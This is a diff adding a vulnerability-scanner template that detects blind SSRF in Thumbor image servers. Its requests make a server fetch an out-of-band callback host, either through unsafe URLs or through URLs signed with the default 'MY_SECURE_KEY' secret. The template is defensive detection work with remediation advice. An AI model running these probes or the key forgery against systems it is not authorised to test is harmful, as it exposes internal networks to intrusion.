@@ -1,0 +1,102 @@
+id: thumbor-ssrf
+
+info:
+  name: Thumbor Unsafe URLs or Default Security Key - Blind SSRF
+  author: pdneo
+  severity: high
+  description: |
+    Thumbor fetches any source image URL when ALLOW_UNSAFE_URL is enabled (the default) or when URLs can be signed with the default SECURITY_KEY "MY_SECURE_KEY". Anyone can then make the server request internal hosts and cloud metadata services (blind SSRF) and use it to process arbitrary images.
+  impact: |
+    Unauthenticated attackers can make Thumbor send HTTP requests to internal services and probe the internal network.
+  remediation: |
+    Set ALLOW_UNSAFE_URL = False, set a long random SECURITY_KEY and sign image URLs on the application side, and restrict sources with ALLOWED_SOURCES.
+  reference:
+    - https://thumbor.readthedocs.io/en/latest/security.html
+    - https://github.com/thumbor/thumbor/blob/master/thumbor/config.py
+    - https://hackerone.com/reports/787240
+  metadata:
+    max-request: 3
+    vendor: thumbor
+    product: thumbor
+  tags: thumbor,ssrf,oast,misconfig,unauth,vuln
+
+variables:
+  meta_path: "meta/{{interactsh-url}}/a.png"
+  # thumbor.url_signers.base64_hmac_sha1: urlsafe base64 (with padding) of HMAC-SHA1(SECURITY_KEY, url)
+  signature: '{{replace(replace(base64(hex_decode(hmac("sha1", meta_path, "MY_SECURE_KEY"))), "+", "-"), "/", "_")}}'
+
+flow: |
+  if (http(1)) {
+    http(2);
+    http(3);
+  }
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/healthcheck"
+
+    matchers-condition: and
+    matchers:
+      - type: dsl
+        internal: true
+        dsl:
+          - 'status_code == 200 && trim_space(body) == "WORKING"'
+
+      - type: regex
+        part: header
+        internal: true
+        regex:
+          - '(?mi)^etag: (?:W/)?"92263e087855af5c050ad1ff7a821310056cdbbf"'
+          - '(?mi)^server: TornadoServer/'
+        condition: or
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/unsafe/meta/{{interactsh-url}}/a.png"
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        name: unsafe-url
+        part: interactsh_protocol
+        words:
+          - "http"
+
+      - type: regex
+        part: interactsh_request
+        regex:
+          - '(?mi)^User-Agent: Thumbor/'
+
+    extractors:
+      - type: regex
+        name: version
+        part: interactsh_request
+        group: 1
+        regex:
+          - '(?mi)^User-Agent: Thumbor/([0-9.]+)'
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/{{signature}}/{{meta_path}}"
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        name: default-security-key
+        part: interactsh_protocol
+        words:
+          - "http"
+
+      - type: regex
+        part: interactsh_request
+        regex:
+          - '(?mi)^User-Agent: Thumbor/'
+
+    extractors:
+      - type: regex
+        name: version
+        part: interactsh_request
+        group: 1
+        regex:
+          - '(?mi)^User-Agent: Thumbor/([0-9.]+)'
